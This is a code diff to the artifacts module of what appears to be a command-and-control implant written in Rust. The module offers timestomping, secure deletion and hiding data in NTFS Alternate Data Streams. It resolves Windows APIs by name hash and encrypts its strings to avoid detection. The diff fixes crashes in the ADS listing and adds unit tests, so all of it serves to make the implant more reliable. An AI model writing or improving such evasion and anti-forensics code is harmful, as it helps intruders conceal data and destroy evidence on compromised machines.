@@ -1,9 +1,9 @@
 // src/agent/artifacts.rs
 //
 // File artifact management primitives for OPSEC:
-//   - Timestomping (copy/set file timestamps)
-//   - Secure deletion (multi-pass overwrite + delete)
-//   - NTFS Alternate Data Streams (write, read, list)
+// - Timestomping (copy/set file timestamps)
+// - Secure deletion (multi-pass overwrite + delete)
+// - NTFS Alternate Data Streams (write, read, list)
 
 use std::fs;
 use std::path::Path;
@@ -86,6 +86,10 @@ fn set_file_times_win(
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"SetFileTime")));
+        // Never call through a null resolution (unfollowable forwarder);
+        // returning FALSE maps to a clean error at the call site instead
+        // of a jump to address 0 that kills the agent.
+        if p == 0 { return 0; }
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h, created, accessed, modified) }
     }
@@ -253,6 +257,86 @@ fn matches_simple_glob(name: &str, pattern: &str) -> bool {
 
 // ── NTFS Alternate Data Streams (Windows) ──────────────────────────────
 
+/// ERROR_HANDLE_EOF: FindNextStreamW reports this through GetLastError
+/// when the enumeration is simply exhausted - the NORMAL end of the loop,
+/// not a failure.
+#[cfg(any(target_os = "windows", test))]
+const ERROR_HANDLE_EOF: u32 = 38;
+
+/// Format one enumerated stream for display, skipping the default
+/// anonymous stream. Pure so the filter/format rules are unit-testable
+/// on every target (and cannot panic).
+#[cfg(any(target_os = "windows", test))]
+fn ads_display_line(name: &str, size: i64) -> Option<String> {
+    if name == aes_str!("::$DATA") {
+        None
+    } else {
+        Some(format!("{} ({} {})", name, size, aes_str!("bytes")))
+    }
+}
+
+/// FindFirstStreamW failure sentinel check. The API fails with
+/// INVALID_HANDLE_VALUE (-1), not NULL - validating only one of the two is
+/// the classic bug that lets a bogus handle reach FindNextStreamW /
+/// FindClose. Pure so the rule is unit-testable off Windows.
+#[cfg(any(target_os = "windows", test))]
+fn is_invalid_find_handle(raw: usize) -> bool {
+    raw == 0 || raw == usize::MAX
+}
+
+/// One enumerated stream, already decoded out of the raw Win32 record.
+#[cfg(any(target_os = "windows", test))]
+struct StreamRec {
+    name: String,
+    size: i64,
+}
+
+/// Core ADS enumeration loop, abstracted over the raw Win32 calls so the
+/// control flow (EOF vs error, exactly-once close, no panicking ops) is
+/// unit-testable without Windows.
+///
+/// Contract:
+/// * `handle` comes from a SUCCESSFUL "first" call and `first_rec` is
+/// the record that call produced.
+/// * `next` returns the next record, or None when FindNextStreamW
+/// returns FALSE; `last_error` then disambiguates normal end
+/// (ERROR_HANDLE_EOF) from a real failure.
+/// * `close` runs exactly once, on every exit path, always with the
+/// original handle (never null, never INVALID_HANDLE_VALUE).
+#[cfg(any(target_os = "windows", test))]
+fn collect_streams<Next, Close, LastErr>(
+    handle: isize,
+    first_rec: StreamRec,
+    mut next: Next,
+    close: Close,
+    mut last_error: LastErr,
+) -> Result<Vec<String>, String>
+where
+    Next: FnMut(isize) -> Option<StreamRec>,
+    Close: FnOnce(isize),
+    LastErr: FnMut() -> u32,
+{
+    let mut out = Vec::new();
+    let mut rec = first_rec;
+    loop {
+        if let Some(line) = ads_display_line(&rec.name, rec.size) {
+            out.push(line);
+        }
+        match next(handle) {
+            Some(r) => rec = r,
+            None => {
+                let err = last_error();
+                close(handle);
+                return if err == ERROR_HANDLE_EOF {
+                    Ok(out)
+                } else {
+                    Err(format!("{}: {} {}", aes_str!("ADS enumeration failed"), aes_str!("error"), err))
+                };
+            }
+        }
+    }
+}
+
 /// Write data to an NTFS Alternate Data Stream.
 /// ADS path format: "C:\path\file.txt:stream_name"
 pub fn ads_write(file_path: &str, stream_name: &str, data: &[u8]) -> Result<String, String> {
@@ -286,11 +370,22 @@ pub fn ads_read(file_path: &str, stream_name: &str) -> Result<Vec<u8>, String> {
 }
 
 /// List all ADS on a file by parsing FindFirstStreamW / FindNextStreamW.
+///
+/// Robustness contract (this command used to kill the agent process):
+/// * an unresolvable API pointer is a clean error, NEVER a call through
+/// address 0;
+/// * FindFirstStreamW failure (INVALID_HANDLE_VALUE or NULL) is a clean
+/// error carrying the GetLastError code, not a crash and not a bogus
+/// "no streams" success;
+/// * the enumeration loop stops on FindNextStreamW == FALSE and treats
+/// ERROR_HANDLE_EOF as the normal end (anything else is an error);
+/// * FindClose runs exactly once and only on a real handle;
+/// * no unwrap/expect/index panics anywhere in the FFI-adjacent path
+/// (release agents build with panic="abort" - any panic IS the crash).
 pub fn ads_list(file_path: &str) -> Result<Vec<String>, String> {
     #[cfg(target_os = "windows")]
     {
         use std::ffi::c_void;
-        use std::ptr;
 
         #[repr(C)]
         struct WIN32_FIND_STREAM_DATA {
@@ -298,62 +393,78 @@ pub fn ads_list(file_path: &str) -> Result<Vec<String>, String> {
             stream_name: [u16; 296],
         }
 
-        /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
-        unsafe fn FindFirstStreamW(filename: *const u16, info_level: u32, data: *mut WIN32_FIND_STREAM_DATA, flags: u32) -> *mut c_void {
-            type F = unsafe extern "system" fn(*const u16, u32, *mut WIN32_FIND_STREAM_DATA, u32) -> *mut c_void;
-            static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
-            let p = *P.get_or_init(||
-                crate::agent::injection::win_resolve::resolve_ptr(
-                    b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"FindFirstStreamW")));
-            let f: F = unsafe { std::mem::transmute(p) };
-            unsafe { f(filename, info_level, data, flags) }
+        impl WIN32_FIND_STREAM_DATA {
+            fn new() -> Self {
+                WIN32_FIND_STREAM_DATA { stream_size: 0, stream_name: [0u16; 296] }
+            }
+
+            /// Decode the record without any panicking op: the name is
+            /// NUL-terminated in practice; if it ever were not, fall back
+            /// to the full buffer instead of indexing past it.
+            fn to_rec(&self) -> StreamRec {
+                let len = self.stream_name.iter()
+                    .position(|&c| c == 0)
+                    .unwrap_or(self.stream_name.len());
+                StreamRec {
+                    name: String::from_utf16_lossy(&self.stream_name[..len]),
+                    size: self.stream_size,
+                }
+            }
         }
-        /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
-        unsafe fn FindNextStreamW(handle: *mut c_void, data: *mut WIN32_FIND_STREAM_DATA) -> i32 {
-            type F = unsafe extern "system" fn(*mut c_void, *mut WIN32_FIND_STREAM_DATA) -> i32;
-            static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
-            let p = *P.get_or_init(||
-                crate::agent::injection::win_resolve::resolve_ptr(
-                    b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"FindNextStreamW")));
-            let f: F = unsafe { std::mem::transmute(p) };
-            unsafe { f(handle, data) }
+
+        /// Resolve a kernel32 export by name hash. `None` means the
+        /// resolver could not find it (e.g. an unfollowable forwarder);
+        /// transmuting and calling 0 here is what used to kill the agent.
+        fn resolve(name: &'static [u8]) -> Option<usize> {
+            let p = crate::agent::injection::win_resolve::resolve_ptr(
+                b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(name));
+            if p == 0 { None } else { Some(p) }
         }
-        /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
-        unsafe fn FindClose(handle: *mut c_void) -> i32 {
-            type F = unsafe extern "system" fn(*mut c_void) -> i32;
-            static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
-            let p = *P.get_or_init(||
-                crate::agent::injection::win_resolve::resolve_ptr(
-                    b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"FindClose")));
-            let f: F = unsafe { std::mem::transmute(p) };
-            unsafe { f(handle) }
-        }
+
+        type FFirst = unsafe extern "system" fn(*const u16, u32, *mut WIN32_FIND_STREAM_DATA, u32) -> *mut c_void;
+        type FNext  = unsafe extern "system" fn(*mut c_void, *mut WIN32_FIND_STREAM_DATA) -> i32;
+        type FClose = unsafe extern "system" fn(*mut c_void) -> i32;
+        type FGle   = unsafe extern "system" fn() -> u32;
+
+        let (p_first, p_next, p_close, p_gle) = match (
+            resolve(b"FindFirstStreamW"),
+            resolve(b"FindNextStreamW"),
+            resolve(b"FindClose"),
+            resolve(b"GetLastError"),
+        ) {
+            (Some(a), Some(b), Some(c), Some(d)) => (a, b, c, d),
+            _ => return Err(aes_str!("ADS enumeration API unavailable")),
+        };
 
         let wide_path: Vec<u16> = file_path.encode_utf16().chain(std::iter::once(0)).collect();
-        let mut data: WIN32_FIND_STREAM_DATA = unsafe { std::mem::zeroed() };
-        let mut streams = Vec::new();
+        let mut data = WIN32_FIND_STREAM_DATA::new();
 
         unsafe {
-            let handle = FindFirstStreamW(wide_path.as_ptr(), 0, &mut data, 0);
-            if handle == (-1isize as *mut c_void) {
-                return Ok(streams); // No streams or error
+            let f_first: FFirst = std::mem::transmute(p_first);
+            let f_next: FNext = std::mem::transmute(p_next);
+            let f_close: FClose = std::mem::transmute(p_close);
+            let f_gle: FGle = std::mem::transmute(p_gle);
+
+            let raw = f_first(wide_path.as_ptr(), 0, &mut data, 0);
+            // Reject BOTH failure sentinels so only a real handle reaches
+            // FindNextStreamW / FindClose.
+            if is_invalid_find_handle(raw as usize) {
+                let err = f_gle();
+                return Err(format!("{} '{}': {} {}", aes_str!("Cannot enumerate streams on"), file_path, aes_str!("error"), err));
             }
+            let handle = raw as isize;
 
-            loop {
-                let name_len = data.stream_name.iter().position(|&c| c == 0).unwrap_or(296);
-                let name = String::from_utf16_lossy(&data.stream_name[..name_len]);
-                // Skip the default ::$DATA stream
-                if name != aes_str!("::$DATA") {
-                    streams.push(format!("{} ({} {})", name, data.stream_size, aes_str!("bytes")));
-                }
-
-                if FindNextStreamW(handle, &mut data) == 0 { break; }
-            }
-
-            FindClose(handle);
+            collect_streams(
+                handle,
+                data.to_rec(),
+                |h| {
+                    let mut d = WIN32_FIND_STREAM_DATA::new();
+                    if f_next(h as *mut c_void, &mut d) == 0 { None } else { Some(d.to_rec()) }
+                },
+                |h| { let _ = f_close(h as *mut c_void); },
+                || f_gle(),
+            )
         }
-
-        Ok(streams)
     }
 
     #[cfg(not(target_os = "windows"))]
@@ -460,12 +571,109 @@ mod tests {
         let _ = fs::remove_dir_all(&dir);
     }
 
+    // ── ADS enumeration control flow (mocked handles, no Windows API) ────
+
+    #[test]
+    fn test_find_handle_sentinels() {
+        // INVALID_HANDLE_VALUE (-1) is the documented failure return and
+        // MUST be rejected; NULL is rejected too (defence in depth); any
+        // real handle passes.
+        assert!(is_invalid_find_handle(usize::MAX));
+        assert!(is_invalid_find_handle(0));
+        assert!(!is_invalid_find_handle(0x149e_dc52_210));
+    }
+
+    #[test]
+    fn test_ads_display_line_skips_default_stream() {
+        assert!(ads_display_line("::$DATA", 1234).is_none());
+    }
+
+    #[test]
+    fn test_ads_display_line_formats_named_stream() {
+        let line = ads_display_line(":secret:$DATA", 42).expect("named stream must be shown");
+        assert!(line.contains(":secret:$DATA"));
+        assert!(line.contains("42"));
+    }
+
+    /// Normal end: records flow until `next` reports None with
+    /// ERROR_HANDLE_EOF; the handle is closed exactly once and named
+    /// streams (not the default one) are returned.
+    #[test]
+    fn test_collect_streams_eof_end_closes_once() {
+        let recs = vec![
+            StreamRec { name: ":a:$DATA".into(), size: 1 },
+            StreamRec { name: "::$DATA".into(), size: 99 },
+        ];
+        let closed = std::cell::Cell::new(0);
+        let closed_with = std::cell::Cell::new(0isize);
+        let idx = std::cell::Cell::new(0usize);
+        let result = collect_streams(
+            0x1234,
+            StreamRec { name: "::$DATA".into(), size: 7 },
+            |_h| {
+                let i = idx.get();
+                idx.set(i + 1);
+                if i < recs.len() {
+                    Some(StreamRec { name: recs[i].name.clone(), size: recs[i].size })
+                } else {
+                    None
+                }
+            },
+            |h| { closed.set(closed.get() + 1); closed_with.set(h); },
+            || ERROR_HANDLE_EOF,
+        );
+        let out = result.expect("EOF must be Ok, not an error");
+        assert_eq!(out.len(), 1, "default stream filtered, named stream kept");
+        assert!(out[0].contains(":a:$DATA"));
+        assert_eq!(closed.get(), 1, "close must run exactly once");
+        assert_eq!(closed_with.get(), 0x1234, "close must get the original handle");
+    }
+
+    /// A FindNextStreamW failure that is NOT EOF surfaces as an error,
+    /// and the handle is still closed exactly once.
+    #[test]
+    fn test_collect_streams_real_error_still_closes() {
+        let closed = std::cell::Cell::new(0);
+        let result = collect_streams(
+            5,
+            StreamRec { name: ":a:$DATA".into(), size: 1 },
+            |_h| None,
+            |_h| closed.set(closed.get() + 1),
+            || 5, // ERROR_ACCESS_DENIED, not EOF
+        );
+        assert!(result.is_err(), "non-EOF failure must be an error");
+        assert_eq!(closed.get(), 1);
+    }
+
+    /// File whose only stream is the default one: Ok(empty), close once.
+    #[test]
+    fn test_collect_streams_no_named_streams() {
+        let closed = std::cell::Cell::new(0);
+        let result = collect_streams(
+            9,
+            StreamRec { name: "::$DATA".into(), size: 0 },
+            |_h| None,
+            |_h| closed.set(closed.get() + 1),
+            || ERROR_HANDLE_EOF,
+        );
+        assert_eq!(result.expect("EOF ok").len(), 0);
+        assert_eq!(closed.get(), 1);
+    }
+
+    /// Non-Windows agents must give the standard loud error for ADS.
+    #[cfg(not(target_os = "windows"))]
+    #[test]
+    fn test_ads_list_non_windows_loud_error() {
+        let err = ads_list("/tmp/whatever").expect_err("ADS is windows-only");
+        assert!(err.contains("Windows-only"), "unexpected error: {}", err);
+    }
+
     #[test]
     fn test_timestomp_epoch() {
         let path = std::env::temp_dir().join("rcm_test_timestomp.tmp");
         fs::write(&path, "test").unwrap();
 
-        // Set to 2020-01-01 00:00:00 UTC
+        // Set to UTC
         let result = timestomp_epoch(&path.to_string_lossy(), 1577836800);
         assert!(result.is_ok());
 
